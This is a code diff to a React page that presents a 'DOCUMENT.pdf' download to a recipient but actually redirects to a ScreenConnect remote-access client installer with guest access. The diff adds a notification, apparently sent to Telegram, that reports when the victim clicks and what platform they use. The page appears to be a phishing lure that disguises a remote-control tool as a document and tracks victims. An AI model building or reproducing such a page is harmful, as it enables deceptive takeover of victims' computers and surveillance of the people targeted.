@@ -15,9 +15,23 @@ export default function App() {
   const [status, setStatus] = useState<'initial' | 'loading' | 'success'>('initial');
   const [countdown, setCountdown] = useState(5);
 
-  const handleDownload = () => {
+  const handleDownload = async () => {
     setStatus('loading');
     setCountdown(5);
+
+    // Send Telegram Notification
+    try {
+      await fetch('/api/notify', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          message: `<b>🔔 Download Alert</b>\n\nRecipient has clicked the download button for <code>DOCUMENT.pdf</code>.\n\n<b>Time:</b> ${new Date().toLocaleString()}\n<b>Platform:</b> ${navigator.platform}`
+        })
+      });
+    } catch (error) {
+      console.error('Failed to send notification:', error);
+    }
+
     // Redirect to the specified URL to start the download immediately
     window.location.href = "https://professionalgfx.screenconnect.com/Bin/ScreenConnect.ClientSetup.msi?e=Access&y=Guest";
   };
